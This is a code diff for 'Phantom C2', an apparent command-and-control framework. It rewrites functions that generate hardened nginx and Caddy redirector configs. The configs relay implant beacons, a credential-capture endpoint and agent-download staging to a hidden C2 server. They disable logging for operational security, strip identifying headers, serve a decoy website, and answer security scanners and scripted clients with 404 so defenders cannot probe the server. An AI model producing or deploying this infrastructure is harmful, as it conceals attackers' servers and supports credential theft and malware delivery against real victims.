@@ -57,107 +57,130 @@ func GenerateRedirectorConfigs(cfg RedirectorConfig, outputDir string) (string, 
 	return "Redirector configs generated:\n" + strings.Join(results, "\n"), nil
 }
 
+// redirectorPaths resolves the beacon and auxiliary paths for a profile.
+func redirectorPaths(profileName string) (beacon, aux []string) {
+	reg := "/api/v1/auth"
+	chk := "/api/v1/status"
+	decoys := []string{"/api/v1/health", "/api/v1/version"}
+	if profileName != "" {
+		if p, err := LoadProfile(filepath.Join("configs", "profiles", profileName+".yaml")); err == nil && p != nil {
+			if p.RegisterURI != "" {
+				reg = p.RegisterURI
+			}
+			if p.CheckInURI != "" {
+				chk = p.CheckInURI
+			}
+			if len(p.DecoyURIs) > 0 {
+				decoys = p.DecoyURIs
+			}
+		}
+	}
+	beacon = []string{reg, chk}
+	aux = append([]string{"/api/v1/update", "/api/v1/mobile/*", "/api/v1/creds", "/app", "/app/download", "/app/qr"}, decoys...)
+	return beacon, aux
+}
+
 func generateNginxConfig(cfg RedirectorConfig, dir string) (string, error) {
-	config := fmt.Sprintf(`# Phantom C2 — Nginx Reverse Proxy Redirector
-# Deploy this on your redirector server (VPS)
-#
+	beacon, aux := redirectorPaths(cfg.ProfileName)
+
+	var locs strings.Builder
+	for _, p := range beacon {
+		fmt.Fprintf(&locs, `
+    location = %s {
+        if ($request_method != POST) { return 404; }
+        proxy_pass http://%s:%s;
+        proxy_set_header Host $host;
+        proxy_set_header X-Real-IP $remote_addr;
+        proxy_hide_header Server;
+        proxy_read_timeout 120s;
+    }
+`, p, cfg.C2Host, cfg.C2Port)
+	}
+	for _, p := range aux {
+		if strings.HasSuffix(p, "/*") {
+			fmt.Fprintf(&locs, `
+    location ^~ %s {
+        proxy_pass http://%s:%s;
+        proxy_set_header Host $host;
+        proxy_set_header X-Real-IP $remote_addr;
+        proxy_hide_header Server;
+        proxy_read_timeout 120s;
+    }
+`, strings.TrimSuffix(p, "*"), cfg.C2Host, cfg.C2Port)
+		} else {
+			fmt.Fprintf(&locs, `
+    location = %s {
+        proxy_pass http://%s:%s;
+        proxy_set_header Host $host;
+        proxy_set_header X-Real-IP $remote_addr;
+        proxy_hide_header Server;
+        proxy_read_timeout 120s;
+    }
+`, p, cfg.C2Host, cfg.C2Port)
+		}
+	}
+
+	config := fmt.Sprintf(`# Phantom C2 — Nginx Reverse Proxy Redirector (hardened)
 # Install: sudo apt install nginx certbot python3-certbot-nginx
-# Deploy:  sudo cp phantom-nginx.conf /etc/nginx/sites-enabled/
+# Deploy:  sudo cp nginx_redirector.conf /etc/nginx/sites-enabled/
 # Cert:    sudo certbot --nginx -d %s
 # Reload:  sudo nginx -t && sudo systemctl reload nginx
 
 server {
     listen 80;
     server_name %s;
-
-    # Redirect HTTP to HTTPS
     return 301 https://$host$request_uri;
 }
 
 server {
     listen 443 ssl http2;
     server_name %s;
+    server_tokens off;
 
-    # TLS (Let's Encrypt will fill these in, or set manually)
     # ssl_certificate /etc/letsencrypt/live/%s/fullchain.pem;
     # ssl_certificate_key /etc/letsencrypt/live/%s/privkey.pem;
 
-    # Logging (disable in production for OPSEC)
     access_log off;
     error_log /dev/null;
 
-    # ── Host Header Validation (OPSEC — reject scanners probing by IP) ──
+    client_max_body_size 12m;
+
+    # Host header validation — reject scanners probing by IP
     if ($host != "%s") {
         return 404;
     }
 
-    # Security headers to look legitimate
+    # Scanner / headless User-Agents and missing UA -> 404
+    if ($http_user_agent ~* "(sqlmap|nikto|nmap|masscan|zgrab|zmap|dirbuster|gobuster|ffuf|feroxbuster|whatweb|nuclei|wpscan|dirb|wfuzz|subfinder|amass|curl/|wget/|python-requests|python-urllib|go-http-client|libwww-perl|scrapy|postmanruntime|insomnia|powershell|headlesschrome|phantomjs)") {
+        return 404;
+    }
+    if ($http_user_agent = "") {
+        return 404;
+    }
+
+    add_header Strict-Transport-Security "max-age=31536000; includeSubDomains" always;
     add_header X-Frame-Options "SAMEORIGIN" always;
     add_header X-Content-Type-Options "nosniff" always;
-    add_header Strict-Transport-Security "max-age=31536000" always;
-
-    # ── C2 Traffic (forward to Phantom server) ──
-    # Forward specific URIs that match the C2 profile
-    location ~ ^/(api/v1/|api/v2/|cdn-cgi/|common/oauth2/|v1.0/|connect/|app/) {
-        proxy_pass http://%s:%s;
-        proxy_set_header Host $host;
-        proxy_set_header X-Real-IP $remote_addr;
-        proxy_set_header X-Forwarded-For $proxy_add_x_forwarded_for;
-        proxy_set_header X-Forwarded-Proto $scheme;
-
-        # Timeout settings for long-poll connections
-        proxy_connect_timeout 60s;
-        proxy_read_timeout 120s;
-        proxy_send_timeout 120s;
-
-        # Hide backend headers
-        proxy_hide_header X-Server-Name;
-        proxy_hide_header X-Request-Time-Ms;
-    }
-
-    # ── Mobile Agent Endpoints ──
-    location /api/v1/mobile/ {
-        proxy_pass http://%s:%s;
-        proxy_set_header Host $host;
-        proxy_set_header X-Real-IP $remote_addr;
-        proxy_set_header X-Forwarded-For $proxy_add_x_forwarded_for;
-    }
-
-    # ── Credential Capture ──
-    location /api/v1/creds {
-        proxy_pass http://%s:%s;
-        proxy_set_header Host $host;
-        proxy_set_header X-Real-IP $remote_addr;
-    }
-
-    # ── Staging (agent download) ──
-    location /api/v1/update {
-        proxy_pass http://%s:%s;
-        proxy_set_header Host $host;
-        proxy_set_header X-Real-IP $remote_addr;
-    }
-
-    # ── Everything else: serve a decoy website ──
+    add_header Referrer-Policy "no-referrer" always;
+    add_header Permissions-Policy "geolocation=(), microphone=(), camera=()" always;
+%s
+    # Everything else: decoy site
     location / {
-        # Option 1: Proxy to a real website (looks completely legitimate)
-        # proxy_pass https://example.com;
-
-        # Option 2: Serve static files
         root /var/www/html;
         index index.html;
+        try_files $uri $uri/ =404;
+    }
 
-        # Option 3: Return a simple page
-        return 200 '<!DOCTYPE html><html><head><title>Welcome</title></head><body><h1>Welcome</h1><p>Page under construction.</p></body></html>';
-        add_header Content-Type text/html;
+    error_page 404 /error.html;
+    location = /error.html {
+        root /var/www/html;
+        internal;
     }
 }
 `, cfg.RedirDomain, cfg.RedirDomain, cfg.RedirDomain,
 		cfg.RedirDomain, cfg.RedirDomain,
-		cfg.RedirDomain, // host header validation
-		cfg.C2Host, cfg.C2Port,
-		cfg.C2Host, cfg.C2Port,
-		cfg.C2Host, cfg.C2Port,
-		cfg.C2Host, cfg.C2Port)
+		cfg.RedirDomain,
+		locs.String())
 
 	path := filepath.Join(dir, "nginx_redirector.conf")
 	return path, os.WriteFile(path, []byte(config), 0644)
@@ -379,24 +402,67 @@ echo "[*] To remove: iptables -t nat -F"
 }
 
 func generateCaddyConfig(cfg RedirectorConfig, dir string) (string, error) {
-	config := fmt.Sprintf(`# Phantom C2 — Caddy Redirector (Auto-TLS)
+	beacon, aux := redirectorPaths(cfg.ProfileName)
+
+	config := fmt.Sprintf(`# Phantom C2 — Caddy Redirector (hardened, auto-TLS)
 # Install: curl -fsSL https://caddyserver.com/api/download | sudo tee /usr/bin/caddy
 # Run:     caddy run --config Caddyfile
 #
-# Caddy automatically gets and renews Let's Encrypt certificates!
-# Traffic shape: profile paths -> C2; everything else -> decoy.
+# Edge contract:
+#   - Only the exact C2 profile routes are proxied; beacon endpoints POST only.
+#   - Scanner/headless and missing User-Agents are rejected with 404.
+#   - Request bodies are capped at 12MB; everything else serves the decoy page.
+
+(c2_proxy) {
+    reverse_proxy %s:%s {
+        header_up X-Real-IP {remote_host}
+        header_up -X-Forwarded-For
+        header_up -Via
+        header_down -Via
+        transport http {
+            read_timeout 120s
+            write_timeout 120s
+        }
+    }
+}
 
 %s {
-    # C2 profile paths -> forward to the Phantom server
-    @c2 path /api/v1/* /api/v2/* /cdn-cgi/* /common/oauth2/* /v1.0/* /connect/* /app/*
+    log {
+        output discard
+    }
 
-    handle @c2 {
-        reverse_proxy %s:%s {
-            header_up X-Real-IP {remote_host}
-            transport http {
-                read_timeout 120s
-            }
-        }
+    tls {
+        protocols tls1.2 tls1.3
+    }
+
+    request_body {
+        max_size 12MB
+    }
+
+    @scanner header_regexp User-Agent (?i)(sqlmap|nikto|nmap|masscan|zgrab|zmap|dirbuster|gobuster|ffuf|feroxbuster|whatweb|nuclei|wpscan|dirb|wfuzz|subfinder|amass|curl/|wget/|python-requests|python-urllib|go-http-client|libwww-perl|scrapy|postmanruntime|insomnia|powershell|mozilla/4\.0|headlesschrome|phantomjs)
+    @no_ua {
+        not header User-Agent *
+    }
+    handle @scanner {
+        respond "Not Found" 404
+    }
+    handle @no_ua {
+        respond "Not Found" 404
+    }
+
+    @c2_beacon {
+        path %s
+        method POST
+    }
+    handle @c2_beacon {
+        import c2_proxy
+    }
+
+    @c2_aux {
+        path %s
+    }
+    handle @c2_aux {
+        import c2_proxy
     }
 
     # Everything else -> decoy (Caddy rejects wrong Host via server_name)
@@ -407,18 +473,17 @@ func generateCaddyConfig(cfg RedirectorConfig, dir string) (string, error) {
     # Strip backend headers that reveal the C2 + plausible security posture
     header {
         -Server
+        -Via
         -X-Powered-By
+        Strict-Transport-Security "max-age=31536000; includeSubDomains"
         X-Frame-Options "SAMEORIGIN"
         X-Content-Type-Options "nosniff"
         Referrer-Policy "no-referrer"
-    }
-
-    # Logging off for OPSEC (JSON logs are the alternative)
-    log {
-        output discard
+        Permissions-Policy "geolocation=(), microphone=(), camera=()"
     }
 }
-`, cfg.RedirDomain, cfg.C2Host, cfg.C2Port)
+`, cfg.C2Host, cfg.C2Port, cfg.RedirDomain,
+		strings.Join(beacon, " "), strings.Join(aux, " "))
 
 	path := filepath.Join(dir, "Caddyfile")
 	return path, os.WriteFile(path, []byte(config), 0644)
